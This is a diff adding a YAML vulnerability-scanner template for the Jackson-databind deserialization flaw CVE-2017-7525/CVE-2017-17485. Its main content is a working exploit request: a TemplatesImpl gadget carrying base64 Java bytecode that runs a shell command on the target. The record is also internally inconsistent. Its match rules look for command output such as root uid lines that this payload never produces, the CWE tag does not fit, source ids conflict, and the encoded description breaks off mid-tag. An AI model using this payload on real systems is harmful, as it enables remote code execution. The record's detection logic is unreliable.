@@ -1,0 +1,144 @@
+Id:
+VulnIde: 'vuln-Tss-19058'
+Name: 'Jackson-databind 反序列化漏洞 CVE-2017-7525+CVE-2017-17485'
+CVEId: 'CVE-2017-7525'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/exploit'
+    Headers: |-
+      Accept: */*
+      User-Agent: Mozilla/5.0 (compatible; MSIE 9.0; Windows NT 6.1; Win64; x64; Trident/5.0)
+      Content-Type: application/json
+    PostData: |-
+      {
+      "param": [
+      "com.sun.org.apache.xalan.internal.xsltc.trax.TemplatesImpl",
+      {
+      "transletBytecodes": [
+      "yv66vgAAADMAKAoABAAUCQADABUHABYHABcBAAVwYXJhbQEAEkxqYXZhL2xhbmcvT2JqZWN0OwEABjxpbml0PgEAAygpVgEABENvZGUBAA9MaW5lTnVtYmVyVGFibGUBABJMb2NhbFZhcmlhYmxlVGFibGUBAAR0aGlzAQAcTGNvbS9iMW5nei9zZWMvbW9kZWwvVGFyZ2V0OwEACGdldFBhcmFtAQAUKClMamF2YS9sYW5nL09iamVjdDsBAAhzZXRQYXJhbQEAFShMamF2YS9sYW5nL09iamVjdDspVgEAClNvdXJjZUZpbGUBAAtUYXJnZXQuamF2YQwABwAIDAAFAAYBABpjb20vYjFuZ3ovc2VjL21vZGVsL1RhcmdldAEAEGphdmEvbGFuZy9PYmplY3QBAAg8Y2xpbml0PgEAEWphdmEvbGFuZy9SdW50aW1lBwAZAQAKZ2V0UnVudGltZQEAFSgpTGphdmEvbGFuZy9SdW50aW1lOwwAGwAcCgAaAB0BABV0b3VjaCAvdG1wL3Byb3ZlMS50eHQIAB8BAARleGVjAQAnKExqYXZhL2xhbmcvU3RyaW5nOylMamF2YS9sYW5nL1Byb2Nlc3M7DAAhACIKABoAIwEAQGNvbS9zdW4vb3JnL2FwYWNoZS94YWxhbi9pbnRlcm5hbC94c2x0Yy9ydW50aW1lL0Fic3RyYWN0VHJhbnNsZXQHACUKACYAFAAhAAMAJgAAAAEAAgAFAAYAAAAEAAEABwAIAAEACQAAAC8AAQABAAAABSq3ACexAAAAAgAKAAAABgABAAAABgALAAAADAABAAAABQAMAA0AAAABAA4ADwABAAkAAAAvAAEAAQAAAAUqtAACsAAAAAIACgAAAAYAAQAAAAoACwAAAAwAAQAAAAUADAANAAAAAQAQABEAAQAJAAAAPgACAAIAAAAGKiu1AAKxAAAAAgAKAAAACgACAAAADgAFAA8ACwAAABYAAgAAAAYADAANAAAAAAAGAAUABgABAAgAGAAIAAEACQAAABYAAgAAAAAACrgAHhIgtgAkV7EAAAAAAAEAEgAAAAIAEw=="
+      ],
+      "transletName": "a.b",
+      "outputProperties": {}
+      }
+      ]
+      }
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Jackson-databind 反序列化漏洞 CVE-2017-7525+CVE-2017-17485
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EJackson-databind 反序列化漏洞 CVE-2017-7525 / CVE-2017-17485%3C/h1%3E
+  %3Ch2%3E漏洞描述%3C/h2%3E
+  %3Cp%3EJackson-databind 支持 %3Ca href="https://github.com/FasterXML/jackson-docs/wiki/JacksonPolymorphicDeserialization"%3EPolymorphic Deserialization%3C/a%3E 特性（默认情况下不开启），当 json 字符串转换的 Target class 中有 polymorph fields，即字段类型为接口、抽象类或 Object 类型时，攻击者可以通过在 json 字符串中指定变量的具体类型 (子类或接口实现类)，来实现实例化指定的类，借助某些特殊的 class，如 TemplatesImpl，可以实现任意代码执行。%3C/p%3E
+  %3Cp%3E所以，本漏洞利用条件如下：%3C/p%3E
+  %3Cul%3E
+  %3Cli%3E
+  %3Cp%3E开启 JacksonPolymorphicDeserialization，即调用以下任意方法%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EobjectMapper.enableDefaultTyping(); // default to using DefaultTyping.OBJECT_AND_NON_CONCRETE
+  objectMapper.enableDefaultTyping(ObjectMapper.DefaultTyping.NON_FINAL);
+  %3C/pre%3E
+  %3C/li%3E
+  %3Cli%3E
+  %3Cp%3ETarget class 需要有无参 constructor%3C/p%3E
+  %3C/li%3E
+  %3Cli%3E
+  %3Cp%3ETarget class 中需要需要有字段类型为 Interface、abstract class、Object，并且使用的 Gadget 需要为其子类 / 实现接口%3C/p%3E
+  %3C/li%3E
+  %3C/ul%3E
+  %3Ch2%3E环境搭建%3C/h2%3E
+  %3Cp%3EVulhub 搭建环境：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Edocker-compose up -d
+  %3C/pre%3E
+  %3Cp%3E环境启动后，Web 运行在 http://your-ip:8080/。%3C/p%3E
+  %3Ch2%3E漏洞复现%3C/h2%3E
+  %3Ch3%3ECVE-2017-7525%3C/h3%3E
+  %3Cp
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-49060）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=149060
+  https://github.com/FasterXML/jackson-docs/wiki/JacksonPolymorphicDeserialization
+  https://b1ngz.github.io/java-deserialization-jdk7u21-gadget-note/
+  https://github.com/FasterXML/jackson-databind/commit/60d459cedcf079c6106ae7da2ac562bc32dcabe1
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Jackson-databind 反序列化漏洞 CVE-2017-7525+CVE-2017-17485
+    Description: |
+      【语料描述】Jackson-databind 反序列化漏洞 CVE-2017-7525+CVE-2017-17485
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EJackson-databind 反序列化漏洞 CVE-2017-7525 / CVE-2017-17485%3C/h1%3E
+      %3Ch2%3E漏洞描述%3C/h2%3E
+      %3Cp%3EJackson-databind 支持 %3Ca href="https://github.com/FasterXML/jackson-docs/wiki/JacksonPolymorphicDeserialization"%3EPolymorphic Deserialization%3C/a%3E 特性（默认情况下不开启），当 json 字符串转换的 Target class 中有 polymorph fields，即字段类型为接口、抽象类或 Object 类型时，攻击者可以通过在 json 字符串中指定变量的具体类型 (子类或接口实现类)，来实现实例化指定的类，借助某些特殊的 class，如 TemplatesImpl，可以实现任意代码执行。%3C/p%3E
+      %3Cp%3E所以，本漏洞利用条件如下：%3C/p%3E
+      %3Cul%3E
+      %3Cli%3E
+      %3Cp%3E开启 JacksonPolymorphicDeserialization，即调用以下任意方法%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EobjectMapper.enableDefaultTyping(); // default to using DefaultTyping.OBJECT_AND_NON_CONCRETE
+      objectMapper.enableDefaultTyping(ObjectMapper.DefaultTyping.NON_FINAL);
+      %3C/pre%3E
+      %3C/li%3E
+      %3Cli%3E
+      %3Cp%3ETarget class 需要有无参 constructor%3C/p%3E
+      %3C/li%3E
+      %3Cli%3E
+      %3Cp%3ETarget class 中需要需要有字段类型为 Interface、abstract class、Object，并且使用的 Gadget 需要为其子类 / 实现接口%3C/p%3E
+      %3C/li%3E
+      %3C/ul%3E
+      %3Ch2%3E环境搭建%3C/h2%3E
+      %3Cp%3EVulhub 搭建环境：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Edocker-compose up -d
+      %3C/pre%3E
+      %3Cp%3E环境启动后，Web 运行在 http://your-ip:8080/。%3C/p%3E
+      %3Ch2%3E漏洞复现%3C/h2%3E
+      %3Ch3%3ECVE-2017-7525%3C/h3%3E
+      %3Cp
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-49060）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-49060)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-49060). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
